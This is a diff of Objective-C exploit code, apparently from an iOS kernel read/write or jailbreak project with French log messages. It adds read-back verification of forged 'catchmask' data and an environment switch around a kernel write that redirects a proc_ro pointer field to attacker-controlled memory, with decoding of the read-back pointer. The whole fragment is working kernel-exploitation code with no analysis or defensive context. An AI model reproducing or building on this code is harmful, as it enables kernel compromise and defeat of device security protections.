@@ -2627,21 +2627,42 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                             @"S42_FORGE_COPIE ecrit=%d catch=%#llx ops=%d",
                             wCount, catchBase, s42]];
 
-                        int wRedir = sW(dp + 0x18, catchBase);
-                        (void)wRedir;
-                        s42++;
-
-                        krw_transport_quiesce(3000);
-
-                        uint64_t check = 0;
-                        sR(dp + 0x18, &check, 8); s42++;
-                        uint64_t checkDec = dec39(check);
-
+                        // v250: verify catchmask writes landed (read back)
+                        uint64_t verQ0 = 0;
+                        sR(catchBase, &verQ0, 8); s42++;
                         [self writeRunLog:[NSString stringWithFormat:
-                            @"S42_FORGE_REDIR cible=%#llx "
-                            @"relu=%#llx dec=%#llx ok=%d ops=%d",
-                            catchBase, check, checkDec,
-                            (checkDec == catchBase) ? 1 : 0, s42]];
+                            @"S42_FORGE_VERIFY q0_wrote=%#llx q0_read=%#llx "
+                            @"match=%d ops=%d",
+                            *(uint64_t *)proBuf, verQ0,
+                            (verQ0 == *(uint64_t *)proBuf) ? 1 : 0, s42]];
+
+                        BOOL skipRedir = (getenv("KRW_NO_REDIR") != NULL);
+
+                        if (!skipRedir) {
+                            [self writeRunLog:@"S42_FORGE_REDIR_BEGIN"];
+                            int wRedir = sW(dp + 0x18, catchBase);
+                            s42++;
+                            [self writeRunLog:[NSString stringWithFormat:
+                                @"S42_FORGE_REDIR_WRITE rc=%d ops=%d",
+                                wRedir, s42]];
+
+                            krw_transport_quiesce(3000);
+
+                            uint64_t check = 0;
+                            sR(dp + 0x18, &check, 8); s42++;
+                            uint64_t checkDec = dec39(check);
+
+                            [self writeRunLog:[NSString stringWithFormat:
+                                @"S42_FORGE_REDIR cible=%#llx "
+                                @"relu=%#llx dec=%#llx ok=%d ops=%d",
+                                catchBase, check, checkDec,
+                                (checkDec == catchBase) ? 1 : 0, s42]];
+                        } else {
+                            [self writeRunLog:[NSString stringWithFormat:
+                                @"S42_FORGE_NOREDIR catch=%#llx "
+                                @"proc_ro=%#llx ops=%d (redirect skipped)",
+                                catchBase, dp + 0x18, s42]];
+                        }
                     } else if (trampForgeWrite) {
                         [self writeRunLog:@"S42_FORGE_WRITE SKIP: "
                             @"KRW_FORGE_DATA absent ou invalide"];
